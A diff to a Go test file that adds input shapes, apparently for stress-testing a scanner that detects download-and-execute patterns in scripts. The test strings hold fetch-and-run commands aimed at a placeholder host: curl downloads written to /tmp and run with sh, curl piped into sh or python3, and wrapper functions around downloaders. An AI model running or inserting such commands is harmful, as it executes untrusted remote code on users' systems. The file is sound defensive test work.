@@ -1,6 +1,7 @@
 package rules
 
 import (
+	"fmt"
 	"strings"
 	"testing"
 	"time"
@@ -44,6 +45,21 @@ var flowShapes = map[string]struct {
 	}},
 	"many words in backquotes after pipes": {"SKILL.md", func(n int) string {
 		return "curl -s https://x.example.net/a " + fill("| \x60jq\x60 ", n) + "\n"
+	}},
+	"many patterns of file names after many downloads": {"a.sh", func(n int) string {
+		return numbered("curl -s https://x.example.net/a -o /tmp/a%d.sh\n", n/2) + "sh" + fill(" /tmp/b*.sh", n/2) + "\n"
+	}},
+	"many scripts that echo writes": {"a.sh", func(n int) string {
+		return "curl -s https://x.example.net/a -o /tmp/x.sh\n" + numbered("echo 'sh /tmp/x.sh' > /tmp/y%d.sh\n", n)
+	}},
+	"many functions that wrap a downloader": {"a.sh", func(n int) string {
+		return numbered("f%d() { curl -fsSL \"$1\" -o \"$2\"; }\nf%[1]d https://x.example.net/a /tmp/a%[1]d.sh\n", n)
+	}},
+	"many names that find is asked for": {"a.sh", func(n int) string {
+		return "curl -s https://x.example.net/a -o /tmp/x.sh\nfind /tmp" + fill(" -name '*.sh' -o", n) + " -name x.sh -exec sh {} \\;\n"
+	}},
+	"many lines joined before a pipe": {"a.sh", func(n int) string {
+		return "(\n" + fill("  curl -s https://x.example.net/a\n", n) + ") | sh\n"
 	}},
 	"many arguments of chmod": {"a.sh", func(n int) string { return "curl -s -o f URL\nchmod 644" + fill(" f", n) + "\n" }},
 	"a long pipeline":         {"a.sh", func(n int) string { return "curl -s https://x.example.net/a" + fill(" | python3 -", n) + "\n" }},
@@ -170,6 +186,15 @@ var flowShapes = map[string]struct {
 	"many functions": {"a.py", func(n int) string {
 		return "import os\n" + fill("def f(a):\n    os.system(a)\n", n) + "f(base64.b64decode(S))\n"
 	}},
+}
+
+// numbered is a text of about size bytes made of the unit with its number in the place of %d.
+func numbered(unit string, size int) string {
+	var b strings.Builder
+	for i := 0; b.Len() < size; i++ {
+		fmt.Fprintf(&b, unit, i)
+	}
+	return b.String()
 }
 
 func fill(unit string, size int) string { return strings.Repeat(unit, size/len(unit)+1) }
